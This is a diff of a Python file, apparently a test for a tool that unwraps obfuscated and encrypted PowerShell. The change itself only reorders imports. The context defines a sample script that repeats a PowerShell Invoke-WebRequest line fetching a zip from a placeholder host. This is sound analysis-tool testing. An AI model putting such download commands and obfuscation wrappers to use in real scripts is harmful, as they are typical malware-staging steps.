@@ -2,10 +2,9 @@ import base64
 import gzip
 import zlib
 
-from wrapping import encrypt_cbc, psobfuscator
-
 from whatwillrun.aes import decrypt_cbc
 from whatwillrun.unwrap import open_blob
+from wrapping import encrypt_cbc, psobfuscator
 
 SCRIPT = "Invoke-WebRequest https://a.example/1.zip -OutFile 1.zip # é\n" * 4
 
